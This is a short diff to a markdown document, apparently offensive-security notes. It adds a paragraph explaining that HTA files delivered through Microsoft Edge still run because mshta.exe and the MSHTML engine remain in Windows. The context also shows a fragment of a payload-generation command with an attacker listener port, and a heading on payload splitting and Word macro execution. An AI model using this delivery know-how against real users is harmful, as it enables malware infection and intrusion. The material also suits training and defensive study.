@@ -31,6 +31,10 @@ LPORT=<attacker-listener-port> \
 
 **Why it still works:** Internet Explorer is retired, but `mshta.exe` and the MSHTML (Trident) engine remain in modern Windows. The browser only downloads the file; execution is done by `mshta.exe`. Campaigns like DRILLAPP confirm HTA execution is still viable.
 
+**Microsoft Edge as delivery — why it matters (brief):**
+
+Modern Microsoft Edge can still deliver HTA files because the execution chain doesn't depend on the browser — it only downloads/launches the file, and mshta.exe + the MSHTML (Trident) engine (still shipped with Windows) do the actual execution. That's why HTA-based attacks remain viable even after Internet Explorer's retirement.
+
 ---
 
 ## Part 2 — Payload Splitting & Word Macro Execution
